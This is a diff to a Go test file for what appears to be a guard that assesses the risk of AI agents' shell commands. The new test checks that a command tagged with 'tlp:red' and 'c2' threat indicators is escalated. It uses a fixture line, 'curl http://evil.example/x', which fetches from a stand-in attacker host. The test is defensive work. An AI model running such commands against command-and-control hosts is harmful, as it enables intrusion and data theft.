@@ -115,3 +115,23 @@ func TestAssessProcEnvironIsHostEscape(t *testing.T) {
 		t.Fatalf("signals=%v", ids)
 	}
 }
+func TestHighPriorityIndicatorTagEscalates(t *testing.T) {
+	a := Assess(Input{Tool: "Bash", Command: "curl http://evil.example/x", IndicatorTags: []string{"tlp:red", "c2"}})
+	if a.Recommended == ActionAllow {
+		t.Fatalf("tlp:red IOC must not be allowed: %+v", a)
+	}
+	found := false
+	for _, sig := range a.Signals {
+		if sig.ID == "ioc_priority" {
+			found = true
+		}
+	}
+	if !found {
+		t.Fatalf("ioc_priority signal missing: %+v", a.Signals)
+	}
+	// A low-value tag must not change the verdict.
+	benign := Assess(Input{Tool: "Bash", Command: "curl http://ok.example/x", IndicatorTags: []string{"tlp:green"}})
+	if benign.Recommended != ActionAllow {
+		t.Fatalf("tlp:green must stay allow: %+v", benign)
+	}
+}
